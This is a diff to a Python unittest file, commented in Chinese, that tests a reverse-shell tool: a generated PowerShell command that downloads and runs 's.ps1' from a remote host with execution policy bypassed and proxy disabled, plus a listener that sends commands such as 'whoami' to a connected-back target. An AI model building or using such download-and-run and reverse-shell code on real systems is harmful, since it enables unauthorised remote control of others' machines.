@@ -2,6 +2,7 @@
 """反弹终端的离线测试：脚本正文、连接命令与本机回环会话。"""
 
 import socket
+import threading
 import time
 import unittest
 from contextlib import suppress
@@ -40,7 +41,8 @@ class ConnectCommandTests(unittest.TestCase):
     def test_command_downloads_script(self):
         text = shell.connect_command("10.0.0.5", 51234)
         self.assertIn("http://10.0.0.5:51234/s.ps1", text)
-        self.assertIn("-ExecutionPolicy Bypass", text)
+        self.assertIn("Bypass", text)
+        self.assertIn("$c.Proxy=$null", text)
         self.assertIn("DownloadString", text)
 
     def test_command_fits_remote_channel(self):
@@ -77,6 +79,12 @@ class ServerTests(unittest.TestCase):
         self.assertIn("目标已连回", self.server.poll())
         self.assertTrue(self.server.send("whoami"))
         self.assertEqual(client.recv(64), b"whoami\r\n")
+
+    def test_waiting_prompt_does_not_mark_connected(self):
+        self.assertFalse(self.server.connected)
+        self.assertIn("等待目标连回", self.server.poll())
+        self.assertFalse(self.server.connected)
+        self.assertEqual(self.server.poll(), "")
 
     def test_send_without_target(self):
         self.assertFalse(self.server.send("whoami"))
@@ -120,7 +128,8 @@ class StreamDecoderTests(unittest.TestCase):
     def test_native_output_uses_stream_decoder(self):
         class _NativeShell:
             def __init__(self):
-                self.chunks = [b"\xd6\xd0", b"\xce\xc4"]  # “中文”的 GBK 编码
+                # “中文”的 GBK 编码，分两块返回模拟 TCP 分片。
+                self.chunks = [b"\xd6\xd0", b"\xce\xc4"]
 
             def poll(self):
                 return self.chunks.pop(0) if self.chunks else b""
@@ -135,10 +144,41 @@ class StreamDecoderTests(unittest.TestCase):
 
         server = shell.ShellServer.__new__(shell.ShellServer)
         server._native_shell = _NativeShell()
+        server._lock = threading.Lock()
+        server._output = []
         server._native_prev_connected = True
         server._native_prev_address = "10.1.1.1"
         server._native_decoder = shell._StreamDecoder()
         self.assertEqual(server.poll() + server.poll(), "中文")
+
+    def test_native_poll_drains_queued_status_text_once(self):
+        class _IdleNativeShell:
+            @staticmethod
+            def poll():
+                return b""
+
+            @staticmethod
+            def connected():
+                return False
+
+            @staticmethod
+            def address():
+                return ""
+
+        server = shell.ShellServer.__new__(shell.ShellServer)
+        server._native_shell = _IdleNativeShell()
+        server._lock = threading.Lock()
+        server._output = [
+            "正在 0.0.0.0:1 等待目标连回…",
+            "\n发送失败：目标连接已断开\n",
+        ]
+        server._native_prev_connected = False
+        server._native_prev_address = ""
+        server._native_decoder = shell._StreamDecoder()
+        drained = server.poll()
+        self.assertIn("等待目标连回", drained)
+        self.assertIn("发送失败", drained)
+        self.assertEqual(server.poll(), "")
 
     def test_utf8_character_split_across_chunks(self):
         decoder = shell._StreamDecoder()
